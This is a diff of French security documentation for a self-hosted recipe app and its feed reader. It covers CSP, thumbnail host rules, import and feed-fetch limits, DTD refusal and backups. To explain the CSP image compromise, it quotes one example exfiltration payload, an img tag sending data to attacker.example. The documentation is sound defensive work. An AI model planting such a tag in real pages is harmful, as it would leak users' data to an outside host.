@@ -51,8 +51,10 @@ Son fonctionnement :
   articles de la page Fils ni écartés ni ajoutés, et en lire un fait
   chercher sa page par le serveur (seulement des adresses déjà dans les
   fils, avec les protections du lecteur de liens; la requête exige
-  `X-Requested-With`, donc la page d'un autre site ne peut pas la lancer). Elle est en `http://`
-  seulement, et en lecture seule : rien n'y marque un article comme vu.
+  `X-Requested-With`, donc la page d'un autre site ne peut pas la lancer).
+  Elle est en `http://` seulement. Elle ne marque aucun article comme vu;
+  lire un article note seulement si sa recette a pu être lue (le ⚠ de la
+  page Fils).
 - **Les autres sites Web ne peuvent pas utiliser l'application par votre
   navigateur.**
   - Les requêtes doivent utiliser une adresse IP, `localhost`, ou un nom
@@ -68,18 +70,16 @@ Son fonctionnement :
   - Une Content-Security-Policy ne permet que les scripts et connexions de
     l'application. HSTS n'est pas envoyé, parce qu'il briserait les ports
     en `http://`. `Referrer-Policy: no-referrer` accompagne chaque réponse.
-  - **Des images de n'importe quel hôte `https://` (un compromis).** Fils
-    affiche la vignette de chaque article directement depuis le blogue.
-    Comme Fils fait partie de la page principale (`#feeds`), toute
-    l'application permet les images de n'importe quel hôte `https://` : un
-    futur bogue qui laisserait entrer du balisage dans une page pourrait
-    faire sortir des données dans l'adresse d'une image
+  - **Des images de n'importe quel hôte `https://` (un compromis).** Les
+    vignettes des fils viennent directement de chaque blogue, donc les deux
+    ports permettent les images de n'importe quel hôte `https://` : un futur
+    bogue qui laisserait entrer du balisage dans une page pourrait faire
+    sortir des données dans l'adresse d'une image
     (`<img src="https://attacker.example/?d=…">`). Les scripts et les
     connexions restent limités à l'application, et aucun référent n'est
-    envoyé. Le port d'On mange quoi? les permet aussi, pour son mode Fils.
-    Le blogue voit l'adresse de votre appareil quand la liste est
-    affichée, sauf si la liste des recettes est en titres. Les vignettes ne sont gardées que
-    d'adresses `https://` au nom d'allure publique : pas d'adresse IP, de
+    envoyé. Le blogue voit l'adresse de votre appareil, sauf si la liste
+    des recettes est en titres. Une vignette n'est gardée que d'une adresse
+    `https://` au nom d'allure publique : pas d'adresse IP, de
     nom d'utilisateur, d'autre port, de `localhost`, de nom sans point ni
     de nom local (`.local`, `.lan`, `.home`, `.internal`, `.localhost`). Le
     nom n'est pas résolu : un nom dont le DNS pointe vers une adresse du
@@ -108,9 +108,9 @@ Son fonctionnement :
     son contenu, pas de son nom. D'un fichier Word, seul le texte du
     document est lu (au plus 20 Mo, parmi au plus 2 000 parties), avec
     defusedxml (DTD et entités refusées), et son XML ne va jamais rien
-    chercher ailleurs. Un fichier texte fait au plus
-    1 Mo, et une page Web ou un SVG est refusé. Aucun de ces fichiers n'est
-    gardé, seulement le texte de la recette.
+    chercher ailleurs. Un fichier texte fait au plus 1 Mo, et une page Web
+    ou un SVG est refusé. Aucun de ces fichiers n'est gardé, seulement le
+    texte de la recette.
   - **Minuterie d'OCR** : l'OCR d'une importation s'arrête 10 minutes après
     son début, la page ou la photo en cours comprise. Elle commence à la
     première page numérisée d'un PDF (la préparation de cette page compte),
@@ -132,22 +132,20 @@ Son fonctionnement :
     pour une sauvegarde complète, vérifié avant de lire la liste des
     fichiers, et taille limitée à la décompression.
   - **Pages téléchargées** : au plus 10 Mo et 30 secondes en tout, quelle
-    que soit la lenteur du serveur, depuis des adresses publiques seulement; chaque redirection est vérifiée
-    de nouveau.
-  - **Fils** : ils passent par le même client et les mêmes limites, de la
-    page du site au fil qu'elle nomme et à chaque article prévisualisé,
-    ajouté ou vérifié en arrière-plan après une actualisation (une page à
-    la fois, au plus 60 par actualisation, seulement les liens des fils);
-    une actualisation prend au plus 2 minutes, 4 fils à la fois (un
-    fil de plus de 200 000 « < » est refusé avant d'être analysé), et au
-    plus 50 fils peuvent être ajoutés. L'analyseur de fils ne va jamais
-    rien chercher lui-même. Un fil avec une déclaration de type de document
-    ou d'entité (DTD), quel que soit le jeu de caractères qu'il nomme, est
-    refusé, comme les anciens fils RSS 0.91 de
+    que soit la lenteur du serveur, depuis des adresses publiques
+    seulement; chaque redirection est vérifiée de nouveau.
+  - **Fils** : ils passent par le même client et les mêmes limites : la
+    page du site, le fil qu'elle nomme, et chaque article prévisualisé,
+    ajouté ou vérifié après une actualisation (une page à la fois, au plus
+    60 par actualisation, seulement les liens des fils). Une actualisation
+    prend au plus 2 minutes, 4 fils à la fois; un fil de plus de 200 000
+    « < » est refusé avant d'être analysé; au plus 50 fils. L'analyseur de
+    fils ne va jamais rien chercher lui-même. Un fil avec une déclaration
+    de type de document ou d'entité (DTD), quel que soit le jeu de
+    caractères qu'il nomme, est refusé, comme les anciens fils RSS 0.91 de
     Netscape, qui en ont une. Le texte des fils n'est affiché que comme
-    texte. Un fichier OPML de fils à importer a au plus 1 Mo, est lu avec
-    les DTD refusées, et chaque adresse est vérifiée comme publique avant
-    d'être enregistrée.
+    texte. Un fichier OPML a au plus 1 Mo, est lu avec les DTD refusées, et
+    chaque adresse est vérifiée comme publique avant d'être enregistrée.
   - **Connexions sortantes** (courriel, liens, cPanel, Let's Encrypt) : le
     certificat est vérifié d'après les racines à jour de l'image, et les
     chaînes passant par une clé d'autorité compromise connue sont refusées
@@ -172,10 +170,10 @@ Son fonctionnement :
   notification et les destinataires récents, le nom et les adresses HTTPS,
   ainsi que `encryption.key`, `admin-password.json` et `data/https/` (le
   certificat et l'identifiant cPanel). Une sauvegarde contient quand même
-  chaque recette, note et photo, sans chiffrement. Les éléments des fils
-  autres que les écartés (vidés compris) sont aussi laissés de côté (ils reviennent à la
-  prochaine actualisation), et les validateurs de cache des fils sont
-  effacés.
+  chaque recette, note et photo, sans chiffrement. Les articles des fils
+  autres que les écartés (vidés compris) sont aussi laissés de côté (ils
+  reviennent à la prochaine actualisation), et les validateurs de cache
+  des fils sont effacés.
 - **Le jeton cPanel** ne peut gérer que le nom enregistré par
   l'application, mais du code qui tournerait dans le conteneur aurait le
   jeton lui-même : donnez-lui une date d'expiration et, là où cPanel le
